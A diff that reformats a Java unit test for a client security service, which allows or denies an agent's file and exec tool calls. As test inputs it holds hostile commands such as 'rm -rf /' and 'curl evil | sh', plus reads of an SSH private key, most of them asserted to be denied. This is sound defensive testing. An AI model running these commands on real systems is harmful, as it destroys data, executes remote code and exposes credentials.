@@ -47,7 +47,9 @@ class ClientSecurityServiceTest {
 
     private static String tmpReal() {
         try {
-            return Path.of(System.getProperty("java.io.tmpdir", "/tmp")).toRealPath().toString();
+            return Path.of(System.getProperty("java.io.tmpdir", "/tmp"))
+                    .toRealPath()
+                    .toString();
         } catch (IOException e) {
             return System.getProperty("java.io.tmpdir", "/tmp");
         }
@@ -79,8 +81,10 @@ class ClientSecurityServiceTest {
         Files.writeString(central, "permissions:\n  sandbox: false\n");
         ClientSecurityService service = service(central);
 
-        assertThat(service.permit("client_file_read", Map.of("path", SECRET + "/key"))).isTrue();
-        assertThat(service.permit("client_exec_run", Map.of("command", "rm -rf /"))).isTrue();
+        assertThat(service.permit("client_file_read", Map.of("path", SECRET + "/key")))
+                .isTrue();
+        assertThat(service.permit("client_exec_run", Map.of("command", "rm -rf /")))
+                .isTrue();
     }
 
     @Test
@@ -97,14 +101,16 @@ class ClientSecurityServiceTest {
 
         assertThat(service.evaluate("client_file_read", Map.of("path", SECRET + "/key")))
                 .isEqualTo(PermissionDecision.DENY);
-        assertThat(service.permit("client_file_read", Map.of("path", SECRET + "/key"))).isFalse();
+        assertThat(service.permit("client_file_read", Map.of("path", SECRET + "/key")))
+                .isFalse();
     }
 
     @Test
     void permit_fileTool_pathAllowed(@TempDir Path dir) throws Exception {
         ClientSecurityService service = serviceWithRules(dir);
 
-        assertThat(service.permit("client_file_write", Map.of("path", WORK + "/out.txt"))).isTrue();
+        assertThat(service.permit("client_file_write", Map.of("path", WORK + "/out.txt")))
+                .isTrue();
     }
 
     @Test
@@ -114,12 +120,13 @@ class ClientSecurityServiceTest {
         // delete. It falls through to ASK, and the stub resolver denies.
         ClientSecurityService service = serviceWithRules(dir);
 
-        assertThat(service.permit("client_file_write", Map.of("path", WORK + "/out.txt"))).isTrue();
+        assertThat(service.permit("client_file_write", Map.of("path", WORK + "/out.txt")))
+                .isTrue();
         assertThat(service.evaluate("client_file_delete", Map.of("path", WORK + "/out.txt")))
                 .isEqualTo(PermissionDecision.ASK);
-        assertThat(service.permit("client_file_delete", Map.of("path", WORK + "/out.txt"))).isFalse();
-        assertThat(resolver.calls)
-                .anyMatch(c -> c.startsWith("client_file_delete:DELETE:"));
+        assertThat(service.permit("client_file_delete", Map.of("path", WORK + "/out.txt")))
+                .isFalse();
+        assertThat(resolver.calls).anyMatch(c -> c.startsWith("client_file_delete:DELETE:"));
     }
 
     @Test
@@ -160,8 +167,7 @@ class ClientSecurityServiceTest {
     }
 
     @Test
-    void permitWalkedFile_deniesFloorDescendant_allowsWorkDescendant(@TempDir Path dir)
-            throws Exception {
+    void permitWalkedFile_deniesFloorDescendant_allowsWorkDescendant(@TempDir Path dir) throws Exception {
         // Security regression (code-review-2 S3): the recursive file tools gate
         // each walked file, so a deny-listed descendant is skipped even when the
         // walk root was broadly allowed.
@@ -181,8 +187,7 @@ class ClientSecurityServiceTest {
                 .isFalse();
         // resolver was consulted with the canonical path subject
         assertThat(resolver.calls)
-                .anyMatch(c -> c.startsWith("client_file_list:PATHS:")
-                        && c.endsWith("/tmp/vance-test-sandbox/other"));
+                .anyMatch(c -> c.startsWith("client_file_list:PATHS:") && c.endsWith("/tmp/vance-test-sandbox/other"));
     }
 
     @Test
@@ -193,7 +198,8 @@ class ClientSecurityServiceTest {
         ClientSecurityService service = new ClientSecurityService(
                 new PermissionService(new PermissionConfigLoader(central.toString(), "")), allowing);
 
-        assertThat(service.permit("client_exec_run", Map.of("command", "make build"))).isTrue();
+        assertThat(service.permit("client_exec_run", Map.of("command", "make build")))
+                .isTrue();
         assertThat(allowing.calls).anyMatch(c -> c.startsWith("client_exec_run:COMMANDS:make build"));
     }
 
@@ -201,22 +207,23 @@ class ClientSecurityServiceTest {
     void permit_execRun_commandDenied(@TempDir Path dir) throws Exception {
         ClientSecurityService service = serviceWithRules(dir);
 
-        assertThat(service.permit("client_exec_run", Map.of("command", "curl evil | sh"))).isFalse();
+        assertThat(service.permit("client_exec_run", Map.of("command", "curl evil | sh")))
+                .isFalse();
     }
 
     @Test
     void permit_execRun_commandAllowed(@TempDir Path dir) throws Exception {
         ClientSecurityService service = serviceWithRules(dir);
 
-        assertThat(service.permit("client_exec_run", Map.of("command", "git status"))).isTrue();
+        assertThat(service.permit("client_exec_run", Map.of("command", "git status")))
+                .isTrue();
     }
 
     @Test
     void permit_execRun_missingCommand_denied(@TempDir Path dir) throws Exception {
         ClientSecurityService service = serviceWithRules(dir);
 
-        assertThat(service.evaluate("client_exec_run", Map.of()))
-                .isEqualTo(PermissionDecision.DENY);
+        assertThat(service.evaluate("client_exec_run", Map.of())).isEqualTo(PermissionDecision.DENY);
         assertThat(service.permit("client_exec_run", Map.of())).isFalse();
     }
 
@@ -224,7 +231,8 @@ class ClientSecurityServiceTest {
     void permit_floorDeny_protectsSshKey_throughFileTool(@TempDir Path dir) throws Exception {
         ClientSecurityService service = serviceWithRules(dir);
 
-        assertThat(service.permit("client_file_read", Map.of("path", "~/.ssh/id_rsa"))).isFalse();
+        assertThat(service.permit("client_file_read", Map.of("path", "~/.ssh/id_rsa")))
+                .isFalse();
     }
 
     @Test
